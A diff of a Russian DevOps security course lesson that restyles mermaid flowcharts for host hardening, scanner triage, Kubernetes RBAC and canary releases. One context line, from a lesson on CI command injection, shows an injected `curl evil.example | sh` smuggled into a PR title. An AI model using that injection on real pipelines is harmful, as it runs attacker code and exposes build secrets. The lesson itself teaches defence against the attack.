@@ -46,7 +46,8 @@ time: "4 ч"
 
 ```mermaid
 flowchart TD
-    A["Хост и SSH"] -->|ufw, nmap| Z["docs/security.md<br>серьёзность, решение,<br>срок, владелец"]
+    %% look file: Z R | main: Z
+    A["Хост и SSH"] -->|ufw, nmap| Z["docs/security.md<br>серьёзность, решение, срок, владелец"]
     B["Образ и репозиторий"] -->|trivy, TruffleHog| Z
     C["Манифесты и кластер"] -->|trivy config, kubectl auth can-i| Z
     D["CI, секреты, логи"] -->|permissions, Vault, audit log| Z
@@ -128,11 +129,12 @@ flowchart TD
 
 ```mermaid
 flowchart TD
+    %% look warn: A | ok: F
     A["Замечание из отчёта"] --> B["Точный компонент<br>и версия"]
     B --> C["Путь к опасному коду"]
     C --> D["Возможный ущерб"]
     D --> E["Исправление или ограничение"]
-    E --> F["Решение, владелец,<br>срок, доказательства"]
+    E --> F["Решение<br>владелец, срок, доказательства"]
 ```
 
 Сканер пометил библиотеку как HIGH: проблема в чтении формата файлов, который «Заметки» не принимают. Ты проверил и фоновые задачи, и другие программы образа, пути не нашлось, исправления пока нет. Запись в `docs/security.md`:
@@ -173,10 +175,11 @@ flowchart TD
 
 ```mermaid
 flowchart TD
+    %% look user: S S2 | ok: R | bad: CA
     S["Субъект<br>ServiceAccount ci-deployer"] --> RB["RoleBinding<br>в namespace notes"]
     RB --> R["Role<br>patch deployments"]
     S2["Тот же субъект"] -.-> CRB["ClusterRoleBinding<br>на cluster-admin"]
-    CRB -.-> CA["Можно всё во всём кластере"]
+    CRB -.-> CA["Можно всё<br>во всём кластере"]
 ```
 
 Сплошная ветка это права под задачу, пунктирную на ревью ищут и убирают. Забытое «временное» разрешение из начала урока находят так:
@@ -344,8 +347,9 @@ Shell получит `echo "Проверяем PR "; curl evil.example | sh; ech
 
 ```mermaid
 flowchart TD
+    %% look ok: D | bad: E
     A["Версия semver<br>и changelog"] --> B["Чек-лист до релиза"]
-    B --> C["Canary:<br>10%, 30%, 60%, 100%"]
+    B --> C["Canary<br>10%, 30%, 60%, 100%"]
     C -->|метрики в норме| D["Релиз завершён,<br>отметка на Grafana"]
     C -->|метрики плохие| E["Откат"]
     E --> F["Разбор причины"]
